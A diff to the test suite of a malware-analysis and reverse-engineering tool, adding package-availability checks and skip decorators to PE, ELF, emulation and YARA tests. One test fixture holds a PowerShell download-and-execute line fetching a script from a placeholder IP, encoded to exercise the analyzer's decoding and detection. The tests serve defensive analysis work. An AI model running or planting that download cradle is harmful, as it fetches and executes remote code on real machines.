@@ -23,6 +23,13 @@ import gnoc_re as R  # noqa: E402
 import gnoc_re_lab as L  # noqa: E402
 
 
+def _have(*mods):
+    """The reverse-engineering lab's packages are optional (requirements.txt lists none of them): without one the
+    code says so in a note, and a test of what it finds has nothing to check."""
+    import importlib.util
+    return all(importlib.util.find_spec(m) for m in mods)
+
+
 # ------------------------------------------------------------------ PE fixtures
 def _fake_embedded_pe():
     """An MZ header whose e_lfanew points at a PE signature with an x86-64 machine word."""
@@ -389,6 +396,7 @@ def _build_pe_virtualalloc_loop(count=50, size_bytes=16 * 1024 * 1024):
 
 # ------------------------------------------------------------------ tests
 class PeDeep(unittest.TestCase):
+    @unittest.skipUnless(_have("pefile"), "needs pefile")
     def test_rich_header_imports_resources_debug_overlay(self):
         overlay = b"PK\x03\x04overlay-data"          # 16 bytes
         raw = _build_pe(overlay=overlay, rwx=True)
@@ -418,6 +426,7 @@ class PeDeep(unittest.TestCase):
         self.assertEqual(d["checksum"]["stored"], "0x0")
         self.assertTrue(d["packed_hints"])
 
+    @unittest.skipUnless(_have("pefile"), "needs pefile")
     def test_embedded_pe_in_rcdata_resource(self):
         raw = _build_pe(resource_type=10, resource_data=_fake_embedded_pe(), debug=False)
         d = L.pe_deep(raw)
@@ -426,6 +435,7 @@ class PeDeep(unittest.TestCase):
         self.assertTrue(any("embedded PE" in i for i in d["indicators"]))
         self.assertEqual(d["resources"][0]["magic"], "pe")
 
+    @unittest.skipUnless(_have("capstone", "pefile"), "needs capstone, pefile")
     def test_code_overview_finds_imported_apis_and_blocks(self):
         raw = _build_pe(debug=False)
         co = L.code_overview(raw, "pe")
@@ -437,6 +447,7 @@ class PeDeep(unittest.TestCase):
         self.assertTrue(any("IsDebuggerPresent" in a for a in apis), apis)
         self.assertIn("pe", "pe")  # explicit: the overview came from the PE branch
 
+    @unittest.skipUnless(_have("elftools"), "needs elftools")
     def test_elf_deep_parses_a_real_binary(self):
         if not os.path.exists("/usr/bin/ls"):
             self.skipTest("no /usr/bin/ls")
@@ -472,6 +483,7 @@ class PeDeep(unittest.TestCase):
         self.assertEqual(len(fat["slices"]), 1)
         self.assertEqual(fat["slices"][0]["cpu"], "x86-64")
 
+    @unittest.skipUnless(_have("pefile", "unicorn"), "needs pefile, unicorn")
     def test_pe_emulation_traces_api_stubs_without_host_calls(self):
         import gnoc_re_dyn as D
         res = D.emulate_pe(data=_build_pe_with_loadlibrary(), max_ins=5000)
@@ -490,6 +502,7 @@ class PeDeep(unittest.TestCase):
         self.assertFalse(res["syscalls"])
         self.assertGreaterEqual(res["iat_written"], 3)
 
+    @unittest.skipUnless(_have("pefile", "unicorn"), "needs pefile, unicorn")
     def test_pe_emulation_caps_total_allocated_memory(self):
         """A sample looping VirtualAlloc(16 MB) must not map hundreds of MB in the host process."""
         import gnoc_re_dyn as D
@@ -503,6 +516,7 @@ class PeDeep(unittest.TestCase):
         self.assertEqual(sum(1 for r in returns if r != "0x0"), 8)
         self.assertEqual(sum(1 for r in returns if r == "0x0"), 42)
 
+    @unittest.skipUnless(_have("capstone", "elftools"), "needs capstone, elftools")
     def test_elf_code_overview_runs_bounded(self):
         if not os.path.exists("/usr/bin/ls"):
             self.skipTest("no /usr/bin/ls")
@@ -735,6 +749,7 @@ class Integration(unittest.TestCase):
             fh.write(data)
         return p
 
+    @unittest.skipUnless(_have("yara"), "needs yara")
     def test_analyze_text_script_merges_decoded_layers_attack_risk_yara(self):
         payload = b'IEX (New-Object Net.WebClient).DownloadString("http://198.51.100.9/a.ps1")'
         enc = base64.b64encode(payload.decode().encode("utf-16-le")).decode()
@@ -754,6 +769,7 @@ class Integration(unittest.TestCase):
         for want in ("MITRE ATT&CK", "indicator score", "## script (powershell)", "## yara (builtin rules)"):
             self.assertIn(want, md)
 
+    @unittest.skipUnless(_have("elftools"), "needs elftools")
     def test_analyze_elf_is_deep_and_does_not_over_alert(self):
         if not os.path.exists("/usr/bin/ls"):
             self.skipTest("no /usr/bin/ls")
@@ -839,6 +855,7 @@ class Integration(unittest.TestCase):
         hits = rules.match(data=blob)
         self.assertIn("gnoc_process_injection", [h.rule for h in hits])
 
+    @unittest.skipUnless(_have("yara"), "needs yara")
     def test_yara_result_carries_offsets(self):
         p = self._write("s.txt", b"this sample says evil things\n")
         res = R.analyze(p, yara_rules='rule hit { strings: $a = "evil things" condition: $a }',
